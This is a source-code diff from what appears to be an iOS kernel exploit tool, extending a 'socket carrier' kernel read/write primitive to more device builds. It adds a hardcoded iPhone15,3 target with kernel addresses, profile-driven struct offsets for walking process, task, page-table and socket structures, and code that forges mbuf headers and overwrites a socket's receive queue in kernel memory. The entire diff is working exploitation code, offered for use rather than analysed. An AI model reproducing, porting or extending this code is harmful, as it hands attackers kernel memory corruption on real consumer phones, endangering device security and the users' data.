@@ -131,27 +131,59 @@ _Static_assert(CY_IOS27_HOST_VM_INFO64_COUNT == 0x68,
 _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
                "HOST_EXTMOD_INFO64 count changed");
 
-static BOOL IsCanonicalKernelAddress(uint64_t address) {
-    // Kernel MTE logical tags occupy bits 59:56. Normalize only that nibble
-    // for the range check while retaining the original tagged address for IO.
+// Active signed-profile va_layout. Address checks normalize a copy for the
+// range test; the caller keeps the original (possibly tagged) pointer for
+// kread/kwrite, as lara-f2 issue #34 requires.
+static const KRWTargetProfile *gKRWAddressProfile = NULL;
+
+void KRWSetAddressLayoutProfile(const KRWTargetProfile *profile) {
+    gKRWAddressProfile = profile;
+}
+
+BOOL KRWIsCanonicalKernelAddressForProfile(uint64_t address,
+                                           const KRWTargetProfile *profile) {
+    if (!address) return NO;
+    if (profile && profile->vaBits) {
+        uint64_t value = address & ~profile->vaTagMask;
+        value &= profile->vaMask;
+        if (value & profile->vaSignBit) value |= ~profile->vaMask;
+        if (value >= profile->vaRangeStart0 &&
+            value < profile->vaRangeEnd0) return YES;
+        if (profile->vaRangeEnd1 > profile->vaRangeStart1 &&
+            value >= profile->vaRangeStart1 &&
+            value < profile->vaRangeEnd1) return YES;
+        return NO;
+    }
+    // Legacy check: kernel MTE tags occupy bits 59:56; normalize only that
+    // nibble for the range test while retaining the tagged address for IO.
     uint64_t normalized = address | 0x0f00000000000000ULL;
     return (normalized & 0xffff800000000000ULL) ==
         0xffff800000000000ULL;
 }
 
-// Both 24B156 socket targets use 39 virtual-address bits. Saved process and
-// file pointers can carry authentication bits above bit 38. The read address
-// comes from the low 39 bits and their sign bit.
+BOOL KRWIsCanonicalKernelAddress(uint64_t address) {
+    return KRWIsCanonicalKernelAddressForProfile(address, gKRWAddressProfile);
+}
+
+static BOOL IsCanonicalKernelAddress(uint64_t address) {
+    return KRWIsCanonicalKernelAddress(address);
+}
+
+// Saved process and file pointers can carry authentication or top-byte tag
+// bits above the VA sign bit. The socket probe reads through the low
+// va_layout bits and their sign extension; the mask comes from the profile.
 static uint64_t SocketPreflightPointer(uint64_t raw) {
-    const uint64_t mask = UINT64_C(0x7fffffffff);
+    const KRWTargetProfile *profile = gKRWAddressProfile;
+    uint64_t mask = (profile && profile->vaBits) ? profile->vaMask
+                                                 : UINT64_C(0x7fffffffff);
+    uint64_t sign = (profile && profile->vaBits) ? profile->vaSignBit
+                                                 : UINT64_C(0x4000000000);
     uint64_t value = raw & mask;
-    return (value & UINT64_C(0x4000000000)) ? value | ~mask : value;
+    return (value & sign) ? value | ~mask : value;
 }
 
 static BOOL IsSocketPreflightPointer(uint64_t value) {
-    return value != 0 &&
-        (value & UINT64_C(0xffffff8000000000)) ==
-            UINT64_C(0xffffff8000000000);
+    return value != 0 && IsCanonicalKernelAddress(value);
 }
 
 // The exact kernel's process table hashes the app-controlled 32-bit PID.
@@ -229,6 +261,13 @@ static const KRWSocketTarget kSocketTargets[] = {
     {"iphone12,8-24B156", 0xfffffff00acff058ULL,
      0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
      0xfffffff00acc0038ULL},
+    // iPhone15,3 / 24B5089g: addresses from ios-offsets-db (profile sha256
+    // cd3704df7953...), cross-checked in the exact kernelcache (sha256
+    // a64302b0b0fa...): ADRP+ADD/LDR/STR xrefs for pid hash descriptor 7,
+    // aperture count pointer 17, aperture table pointer 9, socket debug 33.
+    {"iphone15,3-24B5089g", 0xfffffff00ae3d4f8ULL,
+     0xfffffff007c7b840ULL, 0xfffffff007c7b848ULL,
+     0xfffffff00adfc238ULL},
 };
 
 static const KRWSocketTarget *SocketTargetForProfile(
@@ -835,6 +874,7 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     uint64_t _socketCarrierSocket;
     uint64_t _socketCarrierSavedQueue[6];
     BOOL _socketCarrierActive;
+    BOOL _socketCarrierDisabled;
     BOOL _socketCarrierQueueRestored;
     BOOL _socketCarrierANEStopped;
     BOOL _socketCarrierFaulted;
@@ -959,6 +999,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _socketCarrierFDs[0] = -1;
         _socketCarrierFDs[1] = -1;
         _transport = [KRWTransport new];
+        if (_logger) _transport.logLine = _logger;
         _lastError = @"";
         _runID = NSUUID.UUID.UUIDString;
         _maxWriteValueSlotMask = 1;
@@ -1355,6 +1396,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"unsupported exact target %@/%@", machine, build]
                          code:11 error:error];
     }
+    KRWSetAddressLayoutProfile(_profile);
     [self emit:[NSString stringWithFormat:@"TARGET %@",
         KRWTargetProfileName(_profile)]];
     if (![self loadTemplates:error]) return NO;
@@ -4710,7 +4752,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (BOOL)supportsStableSocketCarrier {
-    return SocketTargetForProfile(_profile) != NULL;
+    return !_socketCarrierDisabled && SocketTargetForProfile(_profile) != NULL;
 }
 
 - (BOOL)isStableSocketCarrierActive {
@@ -4726,7 +4768,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         return YES;
     }
-    return [self runSocketMbufProbeKeepingCarrier:YES error:error];
+    BOOL opened = [self runSocketMbufProbeKeepingCarrier:YES error:error];
+    if (!opened && !_socketCarrierActive) {
+        // Keep the session usable on the ANE transport when the socket
+        // probe cannot complete on this build.
+        _socketCarrierDisabled = YES;
+    }
+    return opened;
 }
 
 - (void)markStableSocketCarrierANEStopped {
@@ -4737,9 +4785,35 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                   error:(NSError **)error {
     const KRWSocketTarget *target = SocketTargetForProfile(_profile);
     if (!self.ready || !target) {
-        return [self fail:@"socket carrier requires an exact 24B156 target"
+        return [self fail:@"socket carrier requires an exact signed target"
                          code:89 error:error];
     }
+    // Carrier offsets come from the signed profile's carrier_offsets block.
+    // Missing fields keep the legacy 24B156 layout so older targets still
+    // work unchanged.
+    const uint32_t offProcRO = _profile->carrierProcRO ?
+        _profile->carrierProcRO : 0x18;
+    const uint32_t offProcROPrTask = _profile->carrierProcROPrTask ?
+        _profile->carrierProcROPrTask : 0x8;
+    const uint32_t offTaskMap = _profile->carrierTaskMap ?
+        _profile->carrierTaskMap : 0x28;
+    const uint32_t offVMMapPmap = _profile->carrierVMMapPmap ?
+        _profile->carrierVMMapPmap : 0x58;
+    const uint32_t offProcFdOfiles = _profile->carrierProcFdOfiles ?
+        _profile->carrierProcFdOfiles : 0xf8;
+    const uint32_t offFileprocFpGlob = _profile->carrierFileprocFpGlob ?
+        _profile->carrierFileprocFpGlob : 0x10;
+    const uint32_t offFileglobSocket = _profile->carrierFileglobSocket ?
+        _profile->carrierFileglobSocket : 0x38;
+    const uint32_t offSocketRcvQueue = _profile->carrierSocketRcvQueue ?
+        _profile->carrierSocketRcvQueue : 0x70;
+    const uint32_t offSocketRcvTail = _profile->carrierSocketRcvTail ?
+        _profile->carrierSocketRcvTail : 0x90;
+    const uint32_t offSocketRcvFlags = _profile->carrierSocketRcvFlags ?
+        _profile->carrierSocketRcvFlags : 0xf0;
+    const uint32_t offPmapRootTte = _profile->carrierPmapRootTte;
+    const uint32_t offPmapRootTtep = _profile->carrierPmapRootTtep ?
+        _profile->carrierPmapRootTtep : 0x8;
 
     // ANE setup issues many model loads per eight-byte kernel read. Keep
     // their ordered journal and trace in memory during a read, then sync
@@ -4903,13 +4977,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             }
             uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
             uint64_t rootVA = 0, rootPA = 0;
-            if (!readPointer(selfProc + 0x18, &procRO,
+            if (!readPointer(selfProc + offProcRO, &procRO,
                              @"process read-only data") ||
-                !readPointer(procRO + 0x8, &task, @"app task") ||
-                !readPointer(task + 0x28, &map, @"app map") ||
-                !readPointer(map + 0x58, &pmap, @"app pmap") ||
-                !readWord(pmap, &rootVA, @"app page-table root") ||
-                !readWord(pmap + 8, &rootPA,
+                !readPointer(procRO + offProcROPrTask, &task, @"app task") ||
+                !readPointer(task + offTaskMap, &map, @"app map") ||
+                !readPointer(map + offVMMapPmap, &pmap, @"app pmap") ||
+                !readWord(pmap + offPmapRootTte, &rootVA, @"app page-table root") ||
+                !readWord(pmap + offPmapRootTtep, &rootPA,
                           @"app physical page-table root")) break;
             rootVA = SocketPreflightPointer(rootVA);
             if (!IsSocketPreflightPointer(rootVA) || !rootPA ||
@@ -5060,14 +5134,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
             uint64_t fileTable = 0, fileproc = 0, fileglob = 0;
             uint64_t slot = 0;
-            if (!readPointer(selfProc + 0xf8, &fileTable,
+            if (!readPointer(selfProc + offProcFdOfiles, &fileTable,
                              @"process file table") ||
                 __builtin_mul_overflow((uint64_t)fds[1], 8ULL, &slot) ||
                 __builtin_add_overflow(fileTable, slot, &slot) ||
                 !readPointer(slot, &fileproc, @"receive fileproc") ||
-                !readPointer(fileproc + 0x10, &fileglob,
+                !readPointer(fileproc + offFileprocFpGlob, &fileglob,
                              @"receive fileglob") ||
-                !readPointer(fileglob + 0x38, &socketAddress,
+                !readPointer(fileglob + offFileglobSocket, &socketAddress,
                              @"receive socket")) {
                 failure = failure ?: @"receive descriptor chain is invalid";
                 break;
@@ -5076,7 +5150,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // The new socket has zero queued bytes, control bytes, and
             // buffer links. Its limits were read before the ANE setup.
             uint64_t flagsAndIdeal = 0, socketDebug = 0;
-            if (!readWord(socketAddress + 0xf0, &flagsAndIdeal,
+            if (!readWord(socketAddress + offSocketRcvFlags, &flagsAndIdeal,
                           @"receive buffer flags") ||
                 !readWord(target->socketDebug + self.slide,
                           &socketDebug, @"socket debug setting")) break;
@@ -5089,11 +5163,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
             KRWSocketMessageHeader *message =
                 (KRWSocketMessageHeader *)((uint8_t *)page + 0x100);
-            message->data = socketAddress + 0x70;
+            message->data = socketAddress + offSocketRcvQueue;
             message->length = 0;
             message->type = 1;       // MT_DATA: ordinary socket payload.
             message->flags = 1;      // M_EXT: data has a separate extent.
-            message->extentData = socketAddress + 0x70;
+            message->extentData = socketAddress + offSocketRcvQueue;
             message->extentSize = sizeof(savedQueue);
             message->extentReference = pageAlias + 0x200;
             __sync_synchronize();
@@ -5103,7 +5177,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // sets the count, first buffer, tail, and last-record link in
             // one operation before this thread calls receive.
             setupWrites |= 1U << 4;
-            if (![self write64MaxAtAddress:socketAddress + 0x90
+            if (![self write64MaxAtAddress:socketAddress + offSocketRcvTail
                                    value:pageAlias + 0x100
                                    error:&operationError]) {
                 failure = [NSString stringWithFormat:
@@ -5229,8 +5303,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 // Socket writes raise the receive byte count. Before the
                 // public API starts, use the carrier to return it to eight
                 // bytes so the paired sender keeps its original capacity.
-                message->data = socketAddress + 0x70;
-                message->extentData = socketAddress + 0x70;
+                message->data = socketAddress + offSocketRcvQueue;
+                message->extentData = socketAddress + offSocketRcvQueue;
                 message->extentSize = 8;
                 message->length = 0;
                 __sync_synchronize();
@@ -5297,8 +5371,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             memcpy(finalQueue, savedQueue, sizeof(finalQueue));
             finalQueue[0] = (savedQueue[0] & UINT64_C(0xffffffff00000000)) |
                 (uint32_t)(0U - (uint32_t)sizeof(finalQueue));
-            message->data = socketAddress + 0x70;
-            message->extentData = socketAddress + 0x70;
+            message->data = socketAddress + offSocketRcvQueue;
+            message->extentData = socketAddress + offSocketRcvQueue;
             message->extentSize = sizeof(finalQueue);
             message->length = 0;
             __sync_synchronize();
@@ -5320,10 +5394,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 if (!(setupWrites & (1U << index))) continue;
                 NSError *repairError = nil;
                 BOOL wrote = index >= 3 && savedQueue[index] == 0 ?
-                    [self zero64AtAddress:socketAddress + 0x70 + index * 8
+                    [self zero64AtAddress:socketAddress + offSocketRcvQueue + index * 8
                                    error:&repairError] :
                     [self write64ExactAtAddress:
-                            socketAddress + 0x70 + index * 8
+                            socketAddress + offSocketRcvQueue + index * 8
                                           value:savedQueue[index]
                                           error:&repairError];
                 if (!wrote) {
